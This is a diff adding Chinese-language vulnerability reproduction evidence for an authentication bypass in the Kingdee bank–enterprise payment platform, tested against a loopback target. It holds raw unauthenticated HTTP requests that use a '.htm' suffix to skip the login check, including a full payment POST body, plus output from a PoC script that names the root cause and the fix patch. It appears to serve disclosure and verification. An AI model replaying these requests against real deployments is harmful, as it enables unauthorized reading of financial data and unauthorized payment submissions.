@@ -1,0 +1,226 @@
+# 复现证据（脱敏）— 靶机回环 http://127.0.0.1:5389，全部请求不带 Cookie
+# 采集时间 2026-12-29 15:22–15:33 UTC；靶机 金蝶BOS银企平台 7.5 / PT176290
+
+## [A] 初始状态（url 未配置）对照组
+
+> GET http://127.0.0.1:5389/business/payment
+
+< HTTP 302 ｜ 响应体 0 字节 ｜ 0.00 秒
+< Content-Length: 0
+< Date: Tue, 29 Dec 2026 15:22:25 GMT
+< Location: /system/ebserver-config/
+
+
+
+> GET http://127.0.0.1:5389/business/payment.htm
+
+< HTTP 500 ｜ 响应体 288 字节 ｜ 0.02 秒
+< Content-Length: 288
+< Content-Type: text/html;charset=UTF-8
+< Date: Tue, 29 Dec 2026 15:22:25 GMT
+< Set-Cookie: JSESSIONID=<redacted>; Path=/; HttpOnly
+
+
+<!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd">
+<html>
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+<title>ERROR</title>
+</head>
+<body>
+	<h1>您访问的资源不存在。</h1>
+</body>
+</html>
+
+## [B] 同一时刻 Tomcat ebservice_web.log（.htm 请求进入 PaymentSerlvet.paymentForm 的证据）
+
+[2026-12-29 23:14:54,685  INFO at com.kingdee.bos.web.manage.patch.PatchListener.clean(PatchListener.java:38)] PatchListener:C:\Kingdee\ebservice705\ebservice_web\WEB-INF\classes
+[2026-12-29 23:14:54,699  INFO at com.kingdee.bos.web.manage.patch.PatchListener.clean(PatchListener.java:41)] dev method：false
+[2026-12-29 23:14:54,724  INFO at com.kingdee.bos.web.framework.DefaultDispatcher.init(DefaultDispatcher.java:122)] DefaultDispatcher初始化...
+[2026-12-29 23:14:55,071  INFO at com.kingdee.bos.web.framework.DefaultDispatcher.init(DefaultDispatcher.java:139)] SimpleDispatcher初始化完成...
+[2026-12-29 23:14:56,639  INFO at com.kingdee.bos.web.manage.common.GuideCheck.doFilter(GuideCheck.java:97)] 请求路径：/system/ebserver-config/
+[2026-12-29 23:14:56,642  INFO at com.kingdee.bos.web.manage.common.GuideCheck.doFilter(GuideCheck.java:116)] ###flag：true
+[2026-12-29 23:22:25,928 ERROR at com.kingdee.bos.web.framework.DefaultDispatcher.processRequest(DefaultDispatcher.java:73)] java.lang.reflect.InvocationTargetException
+[2026-12-29 23:22:25,929 ERROR at com.kingdee.bos.web.framework.DefaultDispatcher.processRequest(DefaultDispatcher.java:75)] java.lang.NullPointerException: 缺少银企服务url配置，请在WEB-INF/ebserverConfig.properties配置url属性
+
+## [C] 配置后端地址后：未登录 GET /business/payment.htm → 200 付款表单（节选）
+
+> GET http://127.0.0.1:5389/business/payment.htm
+
+< HTTP 200 ｜ 响应体 16276 字节 ｜ 0.75 秒
+< Content-Type: text/html;charset=utf-8
+< Date: Tue, 29 Dec 2026 15:24:21 GMT
+< Set-Cookie: JSESSIONID=<redacted>; Path=/; HttpOnly
+
+
+<!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd">
+<html> 
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+...
+<title>业务 - 付款</title>
+<form action="/business/payment" id="payment-form" method="post">
+
+## [D] 初始化完成后：对照 GET → 302 /user/
+
+> GET http://127.0.0.1:5389/business/payment
+
+< HTTP 302 ｜ 响应体 0 字节 ｜ 0.00 秒
+< Content-Length: 0
+< Date: Tue, 29 Dec 2026 15:27:21 GMT
+< Location: /user/
+< Set-Cookie: JSESSIONID=<redacted>; Path=/; HttpOnly
+
+
+
+## [E] 配置模拟行与付款账号后：未登录 POST /business/payment.htm → 后端业务响应
+
+> POST http://127.0.0.1:5389/business/payment.htm
+> Content-Type: application/x-www-form-urlencoded
+
+（请求体 472 字节）
+payerAccNo=6222000000000099&payeeCountry=CN&payeeProvince=%E5%B9%BF%E4%B8%9C&payeeCity=%E6%B7%B1%E5%9C%B3&payeeBankName=VRX%E6%B5%8B%E8%AF%95%E9%93%B6%E8%A1%8C&payeeCnapsCode=102100099996&payeeBankAddr=VRX&payeeAreaCode=0755&payeeAccNo=6222000000000099&payeeAccName=VRX+test&payeeType=company&amount=1.23&currency=CNY&feeType=0&subBizType=pay&use=%E4%B8%9A%E5%8A%A1%E6%94%AF%E4%BB%98&useCode=-1&desc=VRX-9c4e2a71f0b3&verifyField=verifyField&bookingDate=20261229&tokenKey=1
+
+< HTTP 200 ｜ 响应体 130 字节 ｜ 0.64 秒
+< Content-Length: 130
+< Content-Type: text/html;charset=utf-8
+< Date: Tue, 29 Dec 2026 15:29:36 GMT
+
+{"statusMsg":"错误信息：未找到许可，请在银企平台WEB控制台license管理中导入许可文件","status":"error"}
+
+## [F] 对照：同一 POST 打无后缀路径 → 302 /user/
+
+> POST http://127.0.0.1:5389/business/payment
+> Content-Type: application/x-www-form-urlencoded
+
+（请求体 480 字节）
+payerAccNo=6222000000000099&payeeCountry=CN&payeeProvince=%E5%B9%BF%E4%B8%9C&payeeCity=%E6%B7%B1%E5%9C%B3&payeeBankName=VRX%E6%B5%8B%E8%AF%95%E9%93%B6%E8%A1%8C&payeeCnapsCode=102100099996&payeeBankAddr=VRX&payeeAreaCode=0755&payeeAccNo=6222000000000099&payeeAccName=VRX+test&payeeType=company&amount=1.23&currency=CNY&feeType=0&subBizType=pay&use=%E4%B8%9A%E5%8A%A1%E6%94%AF%E4%BB%98&useCode=-1&desc=VRX-CONTROL-9c4e2a71f0b3&verifyField=verifyField&bookingDate=20261229&tokenKey=1
+
+< HTTP 302 ｜ 响应体 0 字节 ｜ 0.00 秒
+< Content-Length: 0
+< Date: Tue, 29 Dec 2026 15:29:36 GMT
+< Location: /user/
+< Set-Cookie: JSESSIONID=<redacted>; Path=/; HttpOnly
+
+
+
+## [G] 宽度：/business/* 对照 vs .htm（同一脚本并排）
+
+CTRL   /business/payment                             -> 302 /user/                   len=0
+BYPASS /business/payment.htm                         -> 500 -                        len=0
+CTRL   /business/balance                             -> 302 /user/                   len=0
+BYPASS /business/balance.htm                         -> 200 -                        len=15280
+CTRL   /business/receipt                             -> 302 /user/                   len=0
+BYPASS /business/receipt.htm                         -> 200 -                        len=12127
+CTRL   /business/query-pay                           -> 302 /user/                   len=0
+BYPASS /business/query-pay.htm                       -> 200 -                        len=22029
+CTRL   /business/detail                              -> 302 /user/                   len=0
+BYPASS /business/detail.htm                          -> 200 -                        len=14940
+CTRL   /business/hisBalance                          -> 302 /user/                   len=0
+BYPASS /business/hisBalance.htm                      -> 200 -                        len=10314
+CTRL   /business/fixedbalance                        -> 302 /user/                   len=0
+BYPASS /business/fixedbalance.htm                    -> 200 -                        len=12088
+CTRL   /business/fixeddetail                         -> 302 /user/                   len=0
+BYPASS /business/fixeddetail.htm                     -> 200 -                        len=12538
+CTRL   /business/currentfixed                        -> 302 /user/                   len=0
+BYPASS /business/currentfixed.htm                    -> 200 -                        len=13623
+CTRL   /business/margindetail                        -> 302 /user/                   len=0
+BYPASS /business/margindetail.htm                    -> 200 -                        len=11102
+CTRL   /business/marginbalance                       -> 302 /user/                   len=0
+BYPASS /business/marginbalance.htm                   -> 200 -                        len=11085
+CTRL   /business/listAvailableBanks                  -> 302 /user/                   len=0
+BYPASS /business/listAvailableBanks.htm              -> 200 -                        len=7313
+CTRL   /business/listLogins                          -> 302 /user/                   len=0
+BYPASS /business/listLogins.htm                      -> 200 -                        len=3523
+CTRL   /business/linkpayment                         -> 302 /user/                   len=0
+BYPASS /business/linkpayment.htm                     -> 500 -                        len=0
+CTRL   /business/query-linkpay                       -> 302 /user/                   len=0
+BYPASS /business/query-linkpay.htm                   -> 200 -                        len=15693
+CTRL   /business/query-receipt                       -> 302 /user/                   len=0
+BYPASS /business/query-receipt.htm                   -> 404 -                        len=0
+CTRL   /business/business/payment                    -> 302 /user/                   len=0
+BYPASS /business/business/payment.htm                -> 404 -                        len=0
+
+## [H] 后缀变体（无 Cookie GET /business/listLogins<末段>）
+
+> GET http://127.0.0.1:5389/business/listLogins.HTM
+< HTTP 200 ｜ 响应体 3730 字节 ｜ 0.39 秒
+> GET http://127.0.0.1:5389/business/listLogins.html
+< HTTP 404 ｜ 响应体 288 字节 ｜ 0.01 秒
+> GET http://127.0.0.1:5389/business/listLogins.foo
+< HTTP 404 ｜ 响应体 288 字节 ｜ 0.01 秒
+> GET http://127.0.0.1:5389/business/listLogins.jsp
+< HTTP 302 ｜ 响应体 0 字节 ｜ 0.00 秒
+< Location: /user/
+
+## [I] 匿名读取付款记录列表
+
+> GET http://127.0.0.1:5389/business/query-pay/query.htm?page=1&pageSize=20
+
+< HTTP 200 ｜ 响应体 116 字节 ｜ 0.09 秒
+< Content-Length: 116
+< Content-Type: text/html;charset=utf-8
+< Date: Tue, 29 Dec 2026 15:56:33 GMT
+
+{"data":{"pageCount":20,"pageNo":1,"totalPage":0,"paymentInfos":[],"pageSize":20,"totalCount":0},"status":"success"}
+
+## [J] PoC 完整运行输出（PowerShell 版 ebg_suffix_auth_bypass.ps1，靶机回环，2026-12-30 00:11）
+
+==========================================================================
+ 金蝶 EAS 银企平台 · 后缀绕过登录校验        补丁 PT182962 修复
+==========================================================================
+ 目标        http://127.0.0.1:5389
+ 时间        2026-12-30 00:11:55
+ 会话        不带 Cookie、不带 Referer
+ 随机标记    2c33afc7a05c
+ 原理        LoginInterceptor：末段含「.」且非 .jsp 结尾 → 不查 session
+             DefaultDispatcher：路由前 strip 掉 (?i)\.htm$ → 对回真实 handler
+             ⇒ 业务路径加 .htm：登录检查看不见，路由器却送回业务方法
+
+--------------------------------------------------------------------------
+一、后缀矩阵   同一 handler，只改末段（无 Cookie  GET /business/listLogins<末段>）
+--------------------------------------------------------------------------
+   末段      登录检查    路由      HTTP    观察
+   (无)      查          —         302     跳转 /user/，未登录被挡
+   .htm      跳过        命中      200     3523 B，拿到「银行前置机列表」页
+   .HTM      跳过        命中      200     3523 B，拿到「银行前置机列表」页
+   .html     跳过        未命中    404     路由器只剥 .htm$，无映射 → 404
+   .foo      跳过        未命中    404     路由器只剥 .htm$，无映射 → 404
+   .jsp      查          —         302     跳转 /user/，未登录被挡
+   读法：带点非 .jsp 的末段全部跳过了登录检查；其中只有 .htm（忽略大小写）能被路由回业务方法
+
+--------------------------------------------------------------------------
+二、业务面   无 Cookie  GET /business/<模块>  对照组 = 同路径不加后缀
+--------------------------------------------------------------------------
+   模块                  不加后缀        .htm    页面大小
+   payment               302 → /user/    500     -
+   balance               302 → /user/    200     15280 B
+   receipt               302 → /user/    200     12127 B
+   query-pay             302 → /user/    200     22029 B
+   detail                302 → /user/    200     14940 B
+   hisBalance            302 → /user/    200     10314 B
+   fixedbalance          302 → /user/    200     12088 B
+   fixeddetail           302 → /user/    200     12538 B
+   currentfixed          302 → /user/    200     13623 B
+   margindetail          302 → /user/    200     11102 B
+   marginbalance         302 → /user/    200     11085 B
+   listAvailableBanks    302 → /user/    200     7313 B
+   listLogins            302 → /user/    200     3523 B
+   linkpayment           302 → /user/    500     -
+   query-linkpay         302 → /user/    200     15693 B
+   匿名可读的业务页：13/15（不加后缀的对照组全部应被弹到 /user/）
+
+--------------------------------------------------------------------------
+三、付款提交   无 Cookie  POST，1.23 CNY，随机标记写入 desc 字段
+--------------------------------------------------------------------------
+   路径                        HTTP    响应
+   /business/payment           302     跳转 /user/（未登录，未受理）
+   /business/payment.htm       200     {"statusMsg":"错误信息：未找到许可，请在银企平台WEB控制台license管理中导入许可文件","status":"error"}
+
+--------------------------------------------------------------------------
+判定
+--------------------------------------------------------------------------
+   登录校验绕过        成立
+   业务页面匿名可读    13/15
+   付款请求            已到达后端业务层
+                      穿过登录检查 → EBService.pay()，停在许可检查（本靶机未导入 license）；落库复核：付款记录中未找到本次随机标记
